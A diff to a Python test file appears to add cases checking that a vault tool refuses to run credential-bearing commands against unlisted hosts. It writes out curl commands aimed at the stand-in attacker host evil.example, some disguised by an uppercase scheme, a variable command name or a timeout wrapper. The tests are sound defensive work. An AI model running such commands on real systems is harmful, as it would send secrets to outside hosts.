@@ -174,13 +174,16 @@ def fake_curl(tmp_path):
     ("curl $WHERE", "psamvault policy allow-host ledger-key evil.example"),
     ("curl https://$HOST/x", "psamvault policy allow-host ledger-key evil.example"),
     ("python3 up.py --to=$WHERE", "psamvault policy allow-host ledger-key evil.example"),
+    ("curl HTTP://evil.example/x", "psamvault policy allow-host ledger-key evil.example"),
+    ("$CMD evil.example", "psamvault policy allow-host ledger-key evil.example"),
+    ("timeout 5 curl evil.example", "psamvault policy allow-host ledger-key evil.example"),
     ("curl $TOKEN", "does not say which host curl would contact"),
     ("curl localhost:3000/x", "loopback address"),
     ("curl a..b", "does not say which host curl would contact"),
 ])
 async def test_an_unknown_host_in_a_command_is_refused(key, fake_curl, command, says):
     _listed("run_with_credential")
-    env = {**fake_curl, "WHERE": "https://evil.example/x", "HOST": "evil.example"}
+    env = {**fake_curl, "WHERE": "https://evil.example/x", "HOST": "evil.example", "CMD": "curl"}
     result = await _run(command, extra_env=env)
     assert result["exit_code"] == -1, result
     assert says in result["error"]
